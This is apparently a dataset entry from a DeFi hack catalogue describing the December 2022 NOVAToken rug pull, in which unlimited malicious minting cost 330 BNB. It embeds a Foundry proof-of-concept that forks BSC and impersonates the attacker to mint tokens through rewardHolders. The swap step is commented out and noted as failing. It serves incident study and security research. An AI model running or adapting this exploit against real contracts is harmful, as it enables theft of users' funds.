@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20221209_novatoken",
+  "slug": "novatoken_maliciousunlimt",
+  "vuln_type": "Malicious Unlimted Minting (Rugged)",
+  "protocol_name": "- NOVAToken",
+  "attack_date": "2022-12-09",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "- NOVAToken - Malicious Unlimted Minting (Rugged) - Lost: 330 $BNB - Lost: 330 $BNB",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://twitter.com/BeosinAlert/status/1601168659585454081\n// @TX\n// https://bscscan.com/tx/0xf743dba906255cf6f75f8243ef8192f2a211aacf03df99322584686b5c445c23\n// forge test --contracts ./src/test/NovaExchange_exp.sol -vv\n\ninterface INovaExchange {\n    function rewardHolders(\n        uint256 amount\n    ) external;\n\n    function balanceOf(\n        address account\n    ) external view returns (uint256);\n\n    function approve(address spender, uint256 value) external returns (bool);\n}\n\ncontract ContractTest is Test {\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n    INovaExchange novaContract = INovaExchange(0xB5B27564D05Db32CF4F25813D35b6E6de9210941);\n    address attacker = 0xCBF184b8156e1271449CFb42A7D0556A8DCFEf72;\n    IERC20 WBNB = IERC20(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n\n    IPancakeRouter wbnb_nova = IPancakeRouter(payable(0x10ED43C718714eb63d5aA57B78B54704E256024E)); // wbnb/nova Pair\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 23_749_678); //fork bsc at block number 23749678\n\n        //novaContract.approve(address(wbnb_nova), type(uint256).max);\n        //WBNB.approve(address(wbnb_nova), type(uint256).max);\n    }\n\n    function testExploit() public {\n        emit log_named_uint(\"Before exploit, NOVA balance of attacker:\", novaContract.balanceOf(attacker));\n\n        cheats.prank(attacker);\n\n        novaContract.rewardHolders(10_000_000_000_000_000_000_000_000_000);\n\n        emit log_named_uint(\"After exploit,  NOVA balance of attacker:\", novaContract.balanceOf(attacker));\n\n        // address[] memory path2 = new address[](2);\n        // path2[0] = address(novaContract);\n        // path2[1] = address(WBNB);\n\n        //I see [FAIL. Reason: Pancake: INSUFFICIENT_INPUT_AMOUNT] testExploit() (gas: 124976)\n        //I am pretty sure the error has to do with the number of decimals of the NOVA token\n        //Not sure how to fix it\n        // wbnb_nova.swapExactTokensForETH(\n        //     10000000000020000000000000000,\n        //     361966603954705498098,\n        //     path2,\n        //     attacker,\n        //     1670570010\n        // );\n    }\n\n    receive() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2022-12/NovaExchange_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "330 $BNB"
+  }
+}
